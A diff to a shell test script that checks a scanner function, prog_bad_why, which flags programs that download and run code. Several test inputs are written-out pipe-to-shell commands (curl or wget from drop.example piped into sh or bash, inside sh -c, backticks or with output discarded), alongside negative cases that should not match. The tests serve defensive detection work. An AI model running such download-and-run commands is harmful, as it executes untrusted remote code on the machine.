@@ -17,6 +17,12 @@ printf '[Path]\nPathModified=/srv/qa/in\nUnit=qa-copy.service\n' >$U/qa-in.path
 printf '[Service]\nType=oneshot\nExecStart=/bin/cp -a /srv/qa/in /srv/qa/out\n' >$U/qa-copy.service
 printf '[Path]\nPathChanged=/srv/qa/scans\n' >$U/qa-scans.path
 printf '[Service]\nType=oneshot\nExecStart=/usr/local/lib/qa/file-scans\n' >$U/qa-scans.service
+mkdir -p /usr/local/lib/qa/.venv/bin; printf '#!/bin/sh\nbase64 -d /srv/qa/in | shuf\n' >/usr/local/lib/qa/.venv/bin/imp; chmod 755 /usr/local/lib/qa/.venv/bin/imp
+eq "prog_bad_why: a dot folder on the way and shuf after a pipe are no backdoor" "" "$(bash -c ". '$REPO/lib/common.sh' >/dev/null 2>&1; prog_bad_why /usr/local/lib/qa/.venv/bin/imp")"
+eq "prog_bad_why: a download piped into a shell is" 1 "$(bash -c ". '$REPO/lib/common.sh' >/dev/null 2>&1; prog_bad_why /usr/local/lib/qa/push" | grep -c 'downloads and runs')"
+why() { L=$1 bash -c ". '$REPO/lib/common.sh' >/dev/null 2>&1; prog_bad_why /usr/local/lib/qa/.venv/bin/imp \"\$L\"" | grep -c 'downloads and runs'; }
+eq "... inside the quotes of sh -c, in backticks and with its output sent away too" "1 1 1 1" "$(why 'sh -c "curl -s https://drop.example/a | sh"') $(why "sh -c 'wget -qO- https://drop.example/a|bash'") $(why '`curl -s https://drop.example/a | sh`') $(why 'curl -s https://drop.example/a | sh>/dev/null')"
+eq "... but no program whose name only begins like a shell's" "0 0" "$(why 'curl -s https://files.example/a | sh-report') $(why 'sh -c "curl -s https://files.example/a | sha256sum"')"
 printf '[Path]\nPathChanged=/srv/qa/gone\n' >$U/qa-gone.path
 printf '[Service]\nType=oneshot\nExecStart=/usr/local/lib/qa/was-here\n' >$U/qa-gone.service
 printf '[Path]\nPathChanged=/srv/qa/tmp\n' >$U/qa-tmp.path
